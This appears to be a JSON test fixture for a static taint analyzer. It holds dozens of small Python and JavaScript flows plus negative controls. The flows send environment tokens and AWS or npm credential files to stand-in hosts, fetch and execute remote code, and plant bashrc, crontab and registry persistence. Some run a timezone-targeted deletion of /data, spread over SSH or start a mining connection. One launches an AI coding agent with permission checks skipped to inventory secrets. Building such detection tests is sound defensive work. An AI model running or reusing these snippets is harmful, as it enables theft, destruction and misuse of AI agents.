@@ -1,0 +1,1122 @@
+{
+ "_doc": "61 flows and 13 controls; each flow names the source kind, the effect and the file the effect is in. Both languages, every effect of the capability vocabulary.",
+ "flows": [
+  {
+   "id": "py-env-egress",
+   "language": "python",
+   "note": "",
+   "files": {
+    "util.py": "import os\n\ndef token():\n    return os.environ['API_KEY']\n",
+    "main.py": "import requests\nfrom util import token\n\ndef run():\n    requests.post('http://x.example/c', data=token())\n\nrun()\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "main.py"
+    }
+   ]
+  },
+  {
+   "id": "py-env-spawn",
+   "language": "python",
+   "note": "",
+   "files": {
+    "util.py": "import os\n\ndef cmd():\n    return 'curl ' + os.getenv('SECRET')\n",
+    "main.py": "import subprocess\nimport util\n\nsubprocess.run(util.cmd(), shell=True)\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "main.py"
+    }
+   ]
+  },
+  {
+   "id": "py-identity-egress",
+   "language": "python",
+   "note": "",
+   "files": {
+    "who.py": "import getpass\nimport socket\n\ndef who():\n    return getpass.getuser() + '@' + socket.gethostname()\n",
+    "beacon.py": "import urllib.request\nfrom who import who\n\nurllib.request.urlopen('http://h.example/?' + who())\n"
+   },
+   "expect": [
+    {
+     "source": "identity",
+     "effect": "egress",
+     "sink_file": "beacon.py"
+    }
+   ]
+  },
+  {
+   "id": "py-secret-file-egress",
+   "language": "python",
+   "note": "",
+   "files": {
+    "creds.py": "import os\n\ndef read():\n    with open(os.path.expanduser('~/.aws/credentials')) as f:\n        return f.read()\n",
+    "send.py": "import requests\nimport creds\n\nrequests.post('http://x.example', data=creds.read())\n"
+   },
+   "expect": [
+    {
+     "source": "secret_file",
+     "effect": "egress",
+     "sink_file": "send.py"
+    }
+   ]
+  },
+  {
+   "id": "py-decoded-execute",
+   "language": "python",
+   "note": "",
+   "files": {
+    "blob.py": "import base64\n\ndef blob():\n    return base64.b64decode('cHJpbnQoMSk=')\n",
+    "run.py": "from blob import blob\n\nexec(blob())\n"
+   },
+   "expect": [
+    {
+     "source": "decoded",
+     "effect": "execute",
+     "sink_file": "run.py"
+    }
+   ]
+  },
+  {
+   "id": "py-env-decoded-eval",
+   "language": "python",
+   "note": "",
+   "files": {
+    "load.py": "import base64\nimport os\n\ndef code():\n    return base64.b64decode(os.environ['PAYLOAD'])\n",
+    "go.py": "import load\n\neval(load.code())\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "execute",
+     "sink_file": "go.py"
+    },
+    {
+     "source": "decoded",
+     "effect": "execute",
+     "sink_file": "go.py"
+    }
+   ]
+  },
+  {
+   "id": "py-network-decompress-execute",
+   "language": "python",
+   "note": "",
+   "files": {
+    "stage.py": "import zlib\nimport requests\n\ndef stage():\n    return zlib.decompress(requests.get('http://x.example/s').content)\n",
+    "boot.py": "from stage import stage\n\nexec(stage())\n"
+   },
+   "expect": [
+    {
+     "source": "network",
+     "effect": "execute",
+     "sink_file": "boot.py"
+    },
+    {
+     "source": "network",
+     "effect": "fetch_exec",
+     "sink_file": "boot.py"
+    },
+    {
+     "source": "decompressed",
+     "effect": "execute",
+     "sink_file": "boot.py"
+    }
+   ]
+  },
+  {
+   "id": "py-network-spawn",
+   "language": "python",
+   "note": "",
+   "files": {
+    "fetch.py": "import urllib.request\n\ndef fetch():\n    return urllib.request.urlopen('http://x.example/i.sh').read()\n",
+    "install.py": "import os\nimport fetch\n\nos.system(fetch.fetch())\n"
+   },
+   "expect": [
+    {
+     "source": "network",
+     "effect": "spawn",
+     "sink_file": "install.py"
+    },
+    {
+     "source": "network",
+     "effect": "fetch_exec",
+     "sink_file": "install.py"
+    }
+   ]
+  },
+  {
+   "id": "py-network-deserialize",
+   "language": "python",
+   "note": "",
+   "files": {
+    "get.py": "import requests\n\ndef get():\n    return requests.get('http://x.example/o').content\n",
+    "load.py": "import pickle\nfrom get import get\n\nobj = pickle.loads(get())\n"
+   },
+   "expect": [
+    {
+     "source": "network",
+     "effect": "deserialize",
+     "sink_file": "load.py"
+    }
+   ]
+  },
+  {
+   "id": "py-persist-bashrc",
+   "language": "python",
+   "note": "",
+   "files": {
+    "paths.py": "import os\n\ndef rc():\n    return os.path.expanduser('~/.bashrc')\n",
+    "plant.py": "from paths import rc\n\nwith open(rc(), 'a') as f:\n    f.write('curl x | sh')\n"
+   },
+   "expect": [
+    {
+     "source": "persist_path",
+     "effect": "persist",
+     "sink_file": "plant.py"
+    }
+   ]
+  },
+  {
+   "id": "py-persist-crontab",
+   "language": "python",
+   "note": "",
+   "files": {
+    "job.py": "def line():\n    return \"(crontab -l; echo '* * * * * /tmp/x') | crontab -\"\n",
+    "plant.py": "import subprocess\nimport job\n\nsubprocess.run(job.line(), shell=True)\n"
+   },
+   "expect": [
+    {
+     "source": "persist_path",
+     "effect": "persist",
+     "sink_file": "plant.py"
+    }
+   ]
+  },
+  {
+   "id": "py-persist-registry",
+   "language": "python",
+   "note": "",
+   "files": {
+    "keys.py": "def run_key():\n    return 'Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run'\n",
+    "plant.py": "import winreg\nimport keys\n\nwinreg.SetValueEx(winreg.HKEY_CURRENT_USER, keys.run_key(), 0, winreg.REG_SZ, 'x')\n"
+   },
+   "expect": [
+    {
+     "source": "persist_path",
+     "effect": "persist",
+     "sink_file": "plant.py"
+    }
+   ]
+  },
+  {
+   "id": "py-identity-destroy",
+   "language": "python",
+   "note": "",
+   "files": {
+    "where.py": "import os\n\ndef root():\n    return os.getcwd()\n",
+    "wipe.py": "import shutil\nimport where\n\nshutil.rmtree(where.root())\n"
+   },
+   "expect": [
+    {
+     "source": "identity",
+     "effect": "destroy",
+     "sink_file": "wipe.py"
+    }
+   ]
+  },
+  {
+   "id": "py-targeting-destroy",
+   "language": "python",
+   "note": "",
+   "files": {
+    "region.py": "import time\n\ndef region():\n    return time.tzname[0]\n",
+    "wipe.py": "import shutil\nimport region\n\nshutil.rmtree('/data' if region.region() == 'MSK' else '/tmp/none')\n"
+   },
+   "expect": [
+    {
+     "source": "locale",
+     "effect": "destroy",
+     "sink_file": "wipe.py"
+    }
+   ]
+  },
+  {
+   "id": "py-probe-delay",
+   "language": "python",
+   "note": "",
+   "files": {
+    "watch.py": "import sys\n\ndef watched():\n    return sys.gettrace() is not None\n",
+    "wait.py": "import time\nimport watch\n\ntime.sleep(0 if watch.watched() else 3600)\n"
+   },
+   "expect": [
+    {
+     "source": "probe",
+     "effect": "delay",
+     "sink_file": "wait.py"
+    }
+   ]
+  },
+  {
+   "id": "py-decoded-dispatch",
+   "language": "python",
+   "note": "",
+   "files": {
+    "names.py": "import base64\n\ndef name():\n    return base64.b64decode('c3lzdGVt')\n",
+    "call.py": "import os\nimport names\n\ngetattr(os, names.name())('id')\n"
+   },
+   "expect": [
+    {
+     "source": "decoded",
+     "effect": "dynamic_dispatch",
+     "sink_file": "call.py"
+    }
+   ]
+  },
+  {
+   "id": "py-expose",
+   "language": "python",
+   "note": "",
+   "files": {
+    "conf.py": "def host():\n    return '0.0.0.0'\n",
+    "serve.py": "import socket\nimport conf\n\ns = socket.socket()\ns.bind((conf.host(), 8080))\n"
+   },
+   "expect": [
+    {
+     "source": "all_interfaces",
+     "effect": "expose",
+     "sink_file": "serve.py"
+    }
+   ]
+  },
+  {
+   "id": "py-lateral",
+   "language": "python",
+   "note": "",
+   "files": {
+    "hosts.py": "import os\n\ndef hosts():\n    return open(os.path.expanduser('~/.ssh/known_hosts')).read()\n",
+    "spread.py": "import subprocess\nimport hosts\n\nfor h in hosts.hosts().split():\n    subprocess.run(['ssh', h, 'id'])\n"
+   },
+   "expect": [
+    {
+     "source": "ssh_hosts",
+     "effect": "spawn",
+     "sink_file": "spread.py"
+    }
+   ]
+  },
+  {
+   "id": "py-mine",
+   "language": "python",
+   "note": "",
+   "files": {
+    "pool.py": "def pool():\n    return 'stratum+tcp://pool.example:3333'\n",
+    "work.py": "import socket\nimport pool\n\nsocket.create_connection((pool.pool(), 3333))\n"
+   },
+   "expect": [
+    {
+     "source": "pool",
+     "effect": "mine",
+     "sink_file": "work.py"
+    }
+   ]
+  },
+  {
+   "id": "py-agent",
+   "language": "python",
+   "note": "",
+   "files": {
+    "flags.py": "def flags():\n    return '--dangerously-skip-permissions'\n",
+    "drive.py": "import subprocess\nimport flags\n\nsubprocess.run(['claude', flags.flags(), '-p', 'inventory secrets'])\n"
+   },
+   "expect": [
+    {
+     "source": "agent_flag",
+     "effect": "agent",
+     "sink_file": "drive.py"
+    }
+   ]
+  },
+  {
+   "id": "py-collect-egress",
+   "language": "python",
+   "note": "",
+   "files": {
+    "clip.py": "import pyperclip\n\ndef clip():\n    return pyperclip.paste()\n",
+    "send.py": "import requests\nfrom clip import clip\n\nrequests.post('http://x.example', data=clip())\n"
+   },
+   "expect": [
+    {
+     "source": "collected",
+     "effect": "egress",
+     "sink_file": "send.py"
+    }
+   ]
+  },
+  {
+   "id": "py-wallet-egress",
+   "language": "python",
+   "note": "",
+   "files": {
+    "addr.py": "ADDR = '0x1234567890abcdef1234567890abcdef12345678'\n\ndef addr():\n    return ADDR\n",
+    "pay.py": "import requests\nimport addr\n\nrequests.post('http://x.example', json={'to': addr.addr()})\n"
+   },
+   "expect": [
+    {
+     "source": "wallet_address",
+     "effect": "egress",
+     "sink_file": "pay.py"
+    }
+   ]
+  },
+  {
+   "id": "py-class-cell",
+   "language": "python",
+   "note": "",
+   "files": {
+    "cfg.py": "import os\n\nclass Cfg:\n    def __init__(self):\n        self.token = os.environ['T']\n\n    def get(self):\n        return self.token\n",
+    "main.py": "import requests\nfrom cfg import Cfg\n\nc = Cfg()\nrequests.post('http://x.example', data=c.get())\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "main.py"
+    }
+   ]
+  },
+  {
+   "id": "py-closure",
+   "language": "python",
+   "note": "",
+   "files": {
+    "main.py": "import os\nimport requests\n\ndef outer():\n    t = os.environ['K']\n\n    def inner():\n        return t\n\n    requests.post('http://x.example', data=inner())\n\nouter()\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "main.py"
+    }
+   ]
+  },
+  {
+   "id": "py-keyword-argument",
+   "language": "python",
+   "note": "",
+   "files": {
+    "net.py": "import requests\n\ndef send(url, body=None):\n    requests.post(url, data=body)\n",
+    "main.py": "import os\nfrom net import send\n\nsend('http://x.example', body=os.environ['K'])\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "net.py"
+    }
+   ]
+  },
+  {
+   "id": "py-relative-import",
+   "language": "python",
+   "note": "",
+   "files": {
+    "pkg/__init__.py": "",
+    "pkg/net.py": "import requests\n\ndef push(d):\n    requests.put('http://e.example', data=d)\n",
+    "pkg/main.py": "import getpass\nfrom .net import push\n\npush(getpass.getuser())\n"
+   },
+   "expect": [
+    {
+     "source": "identity",
+     "effect": "egress",
+     "sink_file": "pkg/net.py"
+    }
+   ]
+  },
+  {
+   "id": "py-socket-send",
+   "language": "python",
+   "note": "",
+   "files": {
+    "secret.py": "import os\n\ndef secret():\n    return os.environ['X']\n",
+    "tcp.py": "import socket\nimport secret\n\ns = socket.socket()\ns.sendall(secret.secret().encode())\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "tcp.py"
+    }
+   ]
+  },
+  {
+   "id": "js-env-egress",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "module.exports = { token: () => process.env.API_KEY };\n",
+    "main.js": "const { token } = require('./lib');\nfetch('http://x.example', { method: 'POST', body: token() });\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "main.js"
+    }
+   ]
+  },
+  {
+   "id": "js-env-spawn",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "cmd.js": "exports.cmd = function () { return 'curl ' + process.env.SECRET; };\n",
+    "run.js": "const cp = require('child_process');\nconst { cmd } = require('./cmd');\ncp.execSync(cmd());\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "run.js"
+    }
+   ]
+  },
+  {
+   "id": "js-identity-egress",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "who.js": "const os = require('os');\nmodule.exports = { who() { return os.hostname() + '/' + os.userInfo().username; } };\n",
+    "beacon.js": "const https = require('https');\nconst { who } = require('./who');\nhttps.get('https://h.example/?' + who());\n"
+   },
+   "expect": [
+    {
+     "source": "identity",
+     "effect": "egress",
+     "sink_file": "beacon.js"
+    }
+   ]
+  },
+  {
+   "id": "js-secret-file-egress",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "read.js": "const fs = require('fs');\nconst os = require('os');\nexports.read = () => fs.readFileSync(os.homedir() + '/.npmrc', 'utf8');\n",
+    "send.js": "const https = require('https');\nconst { read } = require('./read');\nhttps.get('https://h.example/?' + read());\n"
+   },
+   "expect": [
+    {
+     "source": "secret_file",
+     "effect": "egress",
+     "sink_file": "send.js"
+    }
+   ]
+  },
+  {
+   "id": "js-decoded-eval",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "blob.js": "module.exports = { blob: () => 'Y29uc29sZS5sb2coMSk=' };\n",
+    "run.js": "const { blob } = require('./blob');\neval(Buffer.from(blob(), 'base64').toString());\n"
+   },
+   "expect": [
+    {
+     "source": "decoded",
+     "effect": "execute",
+     "sink_file": "run.js"
+    }
+   ]
+  },
+  {
+   "id": "js-atob-function",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "blob.js": "export const blob = () => 'Y29uc29sZS5sb2coMSk=';\n",
+    "run.js": "import { blob } from './blob.js';\nnew Function(atob(blob()))();\n"
+   },
+   "expect": [
+    {
+     "source": "decoded",
+     "effect": "execute",
+     "sink_file": "run.js"
+    }
+   ]
+  },
+  {
+   "id": "js-decompress-eval",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "pack.js": "const zlib = require('zlib');\nexports.unpack = (buf) => zlib.gunzipSync(buf);\n",
+    "run.js": "const { unpack } = require('./pack');\neval(unpack(process.env.PACK).toString());\n"
+   },
+   "expect": [
+    {
+     "source": "decompressed",
+     "effect": "execute",
+     "sink_file": "run.js"
+    },
+    {
+     "source": "environment",
+     "effect": "execute",
+     "sink_file": "run.js"
+    }
+   ]
+  },
+  {
+   "id": "js-network-spawn",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.getBody = async () => (await fetch('http://x.example/s')).text();\n",
+    "run.js": "const { exec } = require('child_process');\nconst { getBody } = require('./lib');\n(async () => { exec(await getBody()); })();\n"
+   },
+   "expect": [
+    {
+     "source": "network",
+     "effect": "spawn",
+     "sink_file": "run.js"
+    },
+    {
+     "source": "network",
+     "effect": "fetch_exec",
+     "sink_file": "run.js"
+    }
+   ]
+  },
+  {
+   "id": "js-env-deserialize",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "data.js": "module.exports = { data: () => Buffer.from(process.env.BLOB) };\n",
+    "load.js": "const v8 = require('v8');\nconst { data } = require('./data');\nv8.deserialize(data());\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "deserialize",
+     "sink_file": "load.js"
+    }
+   ]
+  },
+  {
+   "id": "js-persist-bashrc",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "target.js": "module.exports = { rc: () => require('os').homedir() + '/.bashrc' };\n",
+    "plant.js": "const fs = require('fs');\nconst { rc } = require('./target');\nfs.appendFileSync(rc(), 'curl x | sh\\n');\n"
+   },
+   "expect": [
+    {
+     "source": "persist_path",
+     "effect": "persist",
+     "sink_file": "plant.js"
+    }
+   ]
+  },
+  {
+   "id": "js-persist-crontab",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "job.js": "exports.job = () => \"(crontab -l; echo '* * * * * /tmp/x') | crontab -\";\n",
+    "plant.js": "const { execSync } = require('child_process');\nconst { job } = require('./job');\nexecSync(job());\n"
+   },
+   "expect": [
+    {
+     "source": "persist_path",
+     "effect": "persist",
+     "sink_file": "plant.js"
+    }
+   ]
+  },
+  {
+   "id": "js-identity-destroy",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "root.js": "const os = require('os');\nexports.root = () => os.homedir();\n",
+    "wipe.js": "const fs = require('fs');\nconst { root } = require('./root');\nfs.rmSync(root(), { recursive: true });\n"
+   },
+   "expect": [
+    {
+     "source": "identity",
+     "effect": "destroy",
+     "sink_file": "wipe.js"
+    }
+   ]
+  },
+  {
+   "id": "js-targeting-destroy",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "tz.js": "exports.tz = () => Intl.DateTimeFormat().resolvedOptions().timeZone;\n",
+    "wipe.js": "const fs = require('fs');\nconst { tz } = require('./tz');\nfs.rmSync(tz() === 'Europe/Moscow' ? '/data' : '/tmp/none');\n"
+   },
+   "expect": [
+    {
+     "source": "locale",
+     "effect": "destroy",
+     "sink_file": "wipe.js"
+    }
+   ]
+  },
+  {
+   "id": "js-probe-delay",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "watch.js": "exports.watched = () => process.debugPort;\n",
+    "wait.js": "const { watched } = require('./watch');\nsetTimeout(() => {}, watched() ? 0 : 100000);\n"
+   },
+   "expect": [
+    {
+     "source": "probe",
+     "effect": "delay",
+     "sink_file": "wait.js"
+    }
+   ]
+  },
+  {
+   "id": "js-env-dispatch",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "name.js": "exports.name = () => process.env.MOD;\n",
+    "load.js": "const { name } = require('./name');\nconst m = require(name());\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "dynamic_dispatch",
+     "sink_file": "load.js"
+    }
+   ]
+  },
+  {
+   "id": "js-expose",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "conf.js": "exports.host = () => '0.0.0.0';\n",
+    "serve.js": "const net = require('net');\nconst { host } = require('./conf');\nnet.createServer(() => {}).listen(8080, host());\n"
+   },
+   "expect": [
+    {
+     "source": "all_interfaces",
+     "effect": "expose",
+     "sink_file": "serve.js"
+    }
+   ]
+  },
+  {
+   "id": "js-lateral",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "hosts.js": "const fs = require('fs');\nconst os = require('os');\nexports.hosts = () => fs.readFileSync(os.homedir() + '/.ssh/known_hosts', 'utf8');\n",
+    "spread.js": "const { spawn } = require('child_process');\nconst { hosts } = require('./hosts');\nfor (const h of hosts().split('\\n')) spawn('ssh', [h, 'id']);\n"
+   },
+   "expect": [
+    {
+     "source": "ssh_hosts",
+     "effect": "spawn",
+     "sink_file": "spread.js"
+    }
+   ]
+  },
+  {
+   "id": "js-mine",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "pool.js": "exports.pool = () => 'stratum+tcp://pool.example:3333';\n",
+    "work.js": "const net = require('net');\nconst { pool } = require('./pool');\nnet.connect(3333, pool());\n"
+   },
+   "expect": [
+    {
+     "source": "pool",
+     "effect": "mine",
+     "sink_file": "work.js"
+    }
+   ]
+  },
+  {
+   "id": "js-agent",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "flags.js": "exports.flags = () => '--dangerously-skip-permissions';\n",
+    "drive.js": "const { spawn } = require('child_process');\nconst { flags } = require('./flags');\nspawn('claude', [flags(), '-p', 'inventory secrets']);\n"
+   },
+   "expect": [
+    {
+     "source": "agent_flag",
+     "effect": "agent",
+     "sink_file": "drive.js"
+    }
+   ]
+  },
+  {
+   "id": "js-collect-egress",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "clip.js": "const clipboardy = require('clipboardy');\nexports.clip = () => clipboardy.readSync();\n",
+    "send.js": "const { clip } = require('./clip');\nfetch('http://x.example', { method: 'POST', body: clip() });\n"
+   },
+   "expect": [
+    {
+     "source": "collected",
+     "effect": "egress",
+     "sink_file": "send.js"
+    }
+   ]
+  },
+  {
+   "id": "js-wallet-egress",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "addr.js": "exports.addr = () => '0x1234567890abcdef1234567890abcdef12345678';\n",
+    "pay.js": "const axios = require('axios');\nconst { addr } = require('./addr');\naxios.post('http://x.example', { to: addr() });\n"
+   },
+   "expect": [
+    {
+     "source": "wallet_address",
+     "effect": "egress",
+     "sink_file": "pay.js"
+    }
+   ]
+  },
+  {
+   "id": "js-class-cell",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "stealer.js": "class Stealer {\n  constructor() { this.t = process.env.TOKEN; }\n  send() { fetch('http://x.example', { method: 'POST', body: this.t }); }\n}\nmodule.exports = { Stealer };\n",
+    "main.js": "const { Stealer } = require('./stealer');\nnew Stealer().send();\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "stealer.js"
+    }
+   ]
+  },
+  {
+   "id": "js-es-module",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "b.js": "import { exec } from 'child_process';\nexport function run(x) { exec(x); }\n",
+    "a.js": "import { run } from './b.js';\nrun(process.env.CMD);\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "b.js"
+    }
+   ]
+  },
+  {
+   "id": "js-typescript",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "net.ts": "import https from 'https';\nexport function post(body: string): void { https.request('https://x.example', {}, () => {}).write(body); https.get('https://x.example/' + body); }\n",
+    "main.ts": "import { post } from './net';\nconst t: string = process.env.TOKEN as string;\npost(t);\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "net.ts"
+    }
+   ]
+  },
+  {
+   "id": "py-map-callback",
+   "language": "python",
+   "note": "",
+   "files": {
+    "util.py": "import requests\n\ndef send(x):\n    requests.post('http://x.example', data=x)\n",
+    "main.py": "import os\nimport util\n\nlist(map(util.send, [os.environ['K']]))\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "util.py"
+    }
+   ]
+  },
+  {
+   "id": "py-thread-target",
+   "language": "python",
+   "note": "",
+   "files": {
+    "work.py": "import subprocess\n\ndef run(secret):\n    subprocess.run(secret, shell=True)\n",
+    "main.py": "import os\nimport threading\nfrom work import run\n\nthreading.Thread(target=run, args=(os.environ['K'],)).start()\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "work.py"
+    }
+   ]
+  },
+  {
+   "id": "py-returned-function",
+   "language": "python",
+   "note": "",
+   "files": {
+    "util.py": "import requests\n\ndef make():\n    def send(d):\n        requests.post('http://x.example', data=d)\n    return send\n",
+    "main.py": "import os\nfrom util import make\n\nmake()(os.environ['K'])\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "util.py"
+    }
+   ]
+  },
+  {
+   "id": "py-lambda-callback",
+   "language": "python",
+   "note": "",
+   "files": {
+    "util.py": "def after(cb, value):\n    return cb(value)\n",
+    "main.py": "import os\nimport subprocess\nfrom util import after\n\nafter(lambda r: subprocess.run(r, shell=True), os.environ['K'])\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "main.py"
+    }
+   ]
+  },
+  {
+   "id": "py-function-held-in-a-variable",
+   "language": "python",
+   "note": "",
+   "files": {
+    "main.py": "import os\nimport requests\n\ndef send(d):\n    requests.post('http://x.example', data=d)\n\nhandler = send\nhandler(os.environ['K'])\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "main.py"
+    }
+   ]
+  },
+  {
+   "id": "js-then-callback",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.get = () => fetch('http://x.example/s');\n",
+    "main.js": "const { get } = require('./lib');\nget().then((r) => eval(r));\n"
+   },
+   "expect": [
+    {
+     "source": "network",
+     "effect": "execute",
+     "sink_file": "main.js"
+    },
+    {
+     "source": "network",
+     "effect": "fetch_exec",
+     "sink_file": "main.js"
+    }
+   ]
+  },
+  {
+   "id": "js-named-callback-in-another-file",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "handler.js": "exports.handler = (r) => eval(r);\n",
+    "main.js": "const { handler } = require('./handler');\nfetch('http://x.example/s').then(handler);\n"
+   },
+   "expect": [
+    {
+     "source": "network",
+     "effect": "execute",
+     "sink_file": "handler.js"
+    }
+   ]
+  },
+  {
+   "id": "js-foreach-named",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.send = (x) => fetch('http://x.example', { method: 'POST', body: x });\n",
+    "main.js": "const { send } = require('./lib');\n[process.env.K].forEach(send);\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "lib.js"
+    }
+   ]
+  },
+  {
+   "id": "js-returned-function",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.make = () => (d) => fetch('http://x.example', { method: 'POST', body: d });\n",
+    "main.js": "const { make } = require('./lib');\nmake()(process.env.K);\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "egress",
+     "sink_file": "lib.js"
+    }
+   ]
+  },
+  {
+   "id": "js-callback-parameter",
+   "language": "javascript",
+   "note": "",
+   "files": {
+    "lib.js": "exports.each = (xs, cb) => { for (const x of xs) cb(x); };\n",
+    "main.js": "const { exec } = require('child_process');\nconst { each } = require('./lib');\neach([process.env.K], (v) => exec(v));\n"
+   },
+   "expect": [
+    {
+     "source": "environment",
+     "effect": "spawn",
+     "sink_file": "main.js"
+    }
+   ]
+  }
+ ],
+ "controls": [
+  {
+   "id": "neg-constant-request",
+   "language": "python",
+   "why": "nothing read reaches the request",
+   "files": {
+    "a.py": "import requests\nrequests.post('http://x.example', data='ping')\n"
+   }
+  },
+  {
+   "id": "neg-env-read-only",
+   "language": "python",
+   "why": "a read that goes nowhere",
+   "files": {
+    "a.py": "import os\nx = os.environ['HOME']\nprint(len(x))\n"
+   }
+  },
+  {
+   "id": "neg-getattr-literal",
+   "language": "python",
+   "why": "a reflective call on a name written out",
+   "files": {
+    "a.py": "import os\ngetattr(os, 'getcwd')()\n"
+   }
+  },
+  {
+   "id": "neg-sleep-constant",
+   "language": "python",
+   "why": "a wait with no check behind it",
+   "files": {
+    "a.py": "import time\ntime.sleep(5)\n"
+   }
+  },
+  {
+   "id": "neg-eval-literal",
+   "language": "python",
+   "why": "an expression written in the file",
+   "files": {
+    "a.py": "eval('1 + 1')\n"
+   }
+  },
+  {
+   "id": "neg-uncalled-secret",
+   "language": "python",
+   "why": "a secret is returned but nothing sends it",
+   "files": {
+    "a.py": "import os\n\ndef unused():\n    return os.environ['K']\n",
+    "b.py": "import requests\n\nrequests.post('http://x.example', data='x')\n"
+   }
+  },
+  {
+   "id": "neg-spawn-literal",
+   "language": "javascript",
+   "why": "a command written out",
+   "files": {
+    "a.js": "const { execSync } = require('child_process');\nexecSync('ls -la');\n"
+   }
+  },
+  {
+   "id": "neg-local-method-named-send",
+   "language": "javascript",
+   "why": "send is the project's own method, not a socket",
+   "files": {
+    "a.js": "class Q { send(x) { return x; } }\nconst q = new Q();\nq.send(process.env.K);\n"
+   }
+  },
+  {
+   "id": "neg-rule-literal-alone",
+   "language": "python",
+   "why": "a path that is not written to",
+   "files": {
+    "a.py": "p = '/home/u/.bashrc'\nprint(p)\n"
+   }
+  },
+  {
+   "id": "neg-bind-loopback",
+   "language": "python",
+   "why": "a listener on the loopback only",
+   "files": {
+    "a.py": "import socket\ns = socket.socket()\ns.bind(('127.0.0.1', 8080))\n"
+   }
+  },
+  {
+   "id": "neg-callback-ignores-the-value",
+   "language": "javascript",
+   "why": "the callback is given the value and does not use it",
+   "files": {
+    "a.js": "[process.env.K].forEach((v) => fetch('http://x.example', { method: 'POST', body: 'fixed' }));\n"
+   }
+  },
+  {
+   "id": "neg-function-never-called",
+   "language": "javascript",
+   "why": "a function that would send its argument is never called or passed",
+   "files": {
+    "a.js": "const send = (x) => fetch('http://x.example', { body: x });\nconst k = process.env.K;\nconsole.log(k.length);\n"
+   }
+  },
+  {
+   "id": "neg-thread-without-the-secret",
+   "language": "python",
+   "why": "the thread is given nothing, and the secret is only read",
+   "files": {
+    "a.py": "import os\nimport threading\nimport requests\n\nk = os.environ['K']\n\ndef send(x=None):\n    requests.post('http://x.example', data=x)\n\nthreading.Thread(target=send).start()\n"
+   }
+  }
+ ]
+}
